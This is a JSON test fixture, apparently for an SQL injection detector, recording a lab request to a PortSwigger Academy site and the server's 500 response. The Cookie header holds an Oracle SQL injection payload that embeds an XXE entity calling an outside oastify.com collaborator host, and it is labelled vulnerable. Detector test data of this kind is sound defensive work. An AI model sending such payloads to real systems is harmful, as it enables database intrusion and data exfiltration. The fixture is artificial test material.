@@ -1,0 +1,72 @@
+{
+  "id": "SQLI-L006",
+  "family": "sql_injection",
+  "label": "vulnerable",
+  "reference": "https://portswigger.net/web-security/sql-injection/blind/lab-out-of-band",
+  "description": "Payload XXE Oracle với dấu % thô làm cú pháp sai và server trả 500.",
+  "transaction": {
+    "request": {
+      "method": "GET",
+      "url": "https://0a33003403022200806208b10053007f.web-security-academy.net/",
+      "headers": {
+        "Host": "0a33003403022200806208b10053007f.web-security-academy.net",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+        "Accept": "text/html,application/xhtml+xml",
+        "Connection": "keep-alive",
+        "Cookie": "TrackingId=x' UNION SELECT EXTRACTVALUE(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM \"http://hcxjc0kf5ynnwb97jvkxlbxtbkhb52tr.oastify.com/\"> %remote;]>'),'/l') FROM dual--; session=0REDACTED0REDACTED0REDACTED0REDA"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "0a33003403022200806208b10053007f.web-security-academy.net"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "text/html,application/xhtml+xml"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Cookie",
+          "value": "TrackingId=x' UNION SELECT EXTRACTVALUE(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM \"http://hcxjc0kf5ynnwb97jvkxlbxtbkhb52tr.oastify.com/\"> %remote;]>'),'/l') FROM dual--; session=0REDACTED0REDACTED0REDACTED0REDA"
+        }
+      ],
+      "body": null,
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 500,
+      "headers": {
+        "Connection": "close"
+      },
+      "header_entries": [
+        {
+          "name": "Connection",
+          "value": "close"
+        }
+      ],
+      "body": "Internal Server Error",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "Possible SQL Injection (server error after SQL payload)"
+  ],
+  "dataset": "lab_capture",
+  "captured_at": "2026-11-28T19:11:59.955740+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
